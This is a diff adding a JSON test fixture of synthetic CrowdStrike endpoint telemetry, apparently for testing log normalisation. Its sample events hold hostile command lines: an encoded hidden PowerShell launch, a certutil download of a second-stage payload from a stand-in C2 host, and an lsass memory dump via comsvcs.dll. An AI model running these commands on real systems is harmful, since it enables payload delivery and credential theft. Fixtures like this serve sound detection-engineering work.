@@ -1,0 +1,25 @@
+{
+  "id": "crowdstrike_fdr_polymorphic_json",
+  "category": "edr_xdr_ndr_endpoint",
+  "vendor": "Crowdstrike Fdr Polymorphic",
+  "description": "Enterprise edr xdr ndr endpoint telemetry (JSON) for Crowdstrike Fdr Polymorphic [wave2]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"event_simpleName\":\"ProcessRollup2\",\"aid\":\"cs-aid-0001\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-ALICE\",\"timestamp\":\"1795875721120\",\"ContextTimeStamp\":\"1795875721.120\",\"ImageFileName\":\"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe\",\"CommandLine\":\"powershell.exe -NoP -W Hidden -Enc SQBFAFgA\",\"SHA256HashData\":\"1111111111111111111111111111111111111111111111111111111111110001\",\"TargetProcessId\":\"6412\",\"ParentProcessId\":\"4120\",\"UserName\":\"alice\",\"UserSid\":\"S-1-5-21-1001-2002-3003-1104\"}",
+    "{\"event_simpleName\":\"DnsRequest\",\"aid\":\"cs-aid-0001\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-ALICE\",\"timestamp\":\"1795875724230\",\"ContextTimeStamp\":\"1795875724.230\",\"DomainName\":\"c2.example.net\",\"RequestType\":\"1\",\"ContextProcessId\":\"6412\",\"IP4Records\":\"203.0.113.199\"}",
+    "{\"event_simpleName\":\"NetworkConnectIP4\",\"aid\":\"cs-aid-0001\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-ALICE\",\"timestamp\":\"1795875726340\",\"ContextTimeStamp\":\"1795875726.340\",\"LocalAddressIP4\":\"10.20.1.15\",\"LocalPort\":\"51422\",\"RemoteAddressIP4\":\"203.0.113.199\",\"RemotePort\":\"443\",\"Protocol\":\"6\",\"ConnectionDirection\":\"0\",\"ContextProcessId\":\"6412\"}",
+    "{\"event_simpleName\":\"UserLogon\",\"aid\":\"cs-aid-0002\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"SRV-DC-01\",\"timestamp\":\"1795875730450\",\"ContextTimeStamp\":\"1795875730.450\",\"UserName\":\"svc_ad_admin\",\"LogonDomain\":\"CORP\",\"LogonType\":\"3\",\"RemoteAddressIP4\":\"10.20.0.8\",\"AuthenticationPackage\":\"Kerberos\",\"UserIsAdmin\":\"1\"}",
+    "{\"event_simpleName\":\"ProcessRollup2\",\"aid\":\"cs-aid-0003\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-BOB\",\"timestamp\":\"1795875734560\",\"ContextTimeStamp\":\"1795875734.560\",\"ImageFileName\":\"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\certutil.exe\",\"CommandLine\":\"certutil.exe -urlcache -f https://c2.example.net/stage2.bin C:\\\\Temp\\\\s2.bin\",\"SHA256HashData\":\"4444444444444444444444444444444444444444444444444444444444440004\",\"TargetProcessId\":\"3910\",\"ParentProcessId\":\"3880\",\"UserName\":\"bob\",\"UserSid\":\"S-1-5-21-1001-2002-3003-1105\"}",
+    "{\"event_simpleName\":\"DnsRequest\",\"aid\":\"cs-aid-0003\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-BOB\",\"timestamp\":\"1795875736670\",\"ContextTimeStamp\":\"1795875736.670\",\"DomainName\":\"phish.example.org\",\"RequestType\":\"1\",\"ContextProcessId\":\"3910\",\"IP4Records\":\"192.0.2.66\"}",
+    "{\"event_simpleName\":\"NetworkConnectIP4\",\"aid\":\"cs-aid-0003\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-BOB\",\"timestamp\":\"1795875738780\",\"ContextTimeStamp\":\"1795875738.780\",\"LocalAddressIP4\":\"10.20.1.16\",\"LocalPort\":\"52104\",\"RemoteAddressIP4\":\"192.0.2.66\",\"RemotePort\":\"443\",\"Protocol\":\"6\",\"ConnectionDirection\":\"0\",\"ContextProcessId\":\"3910\"}",
+    "{\"event_simpleName\":\"UserLogon\",\"aid\":\"cs-aid-0006\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"SRV-WEB-01\",\"timestamp\":\"1795875742890\",\"ContextTimeStamp\":\"1795875742.890\",\"UserName\":\"svc_deploy\",\"LogonDomain\":\"CORP\",\"LogonType\":\"10\",\"RemoteAddressIP4\":\"10.20.0.5\",\"AuthenticationPackage\":\"Negotiate\",\"UserIsAdmin\":\"1\"}",
+    "{\"event_simpleName\":\"ProcessRollup2\",\"aid\":\"cs-aid-0005\",\"cid\":\"cs-cid-9999\",\"ComputerName\":\"WKSTN-CHARLIE\",\"timestamp\":\"1795875746910\",\"ContextTimeStamp\":\"1795875746.910\",\"ImageFileName\":\"\\\\Device\\\\HarddiskVolume3\\\\Windows\\\\System32\\\\rundll32.exe\",\"CommandLine\":\"rundll32.exe comsvcs.dll, MiniDump 612 C:\\\\Temp\\\\lsass.dmp full\",\"SHA256HashData\":\"6666666666666666666666666666666666666666666666666666666666660006\",\"TargetProcessId\":\"8840\",\"ParentProcessId\":\"8810\",\"UserName\":\"charlie\",\"UserSid\":\"S-1-5-21-1001-2002-3003-1106\"}"
+  ]
+}
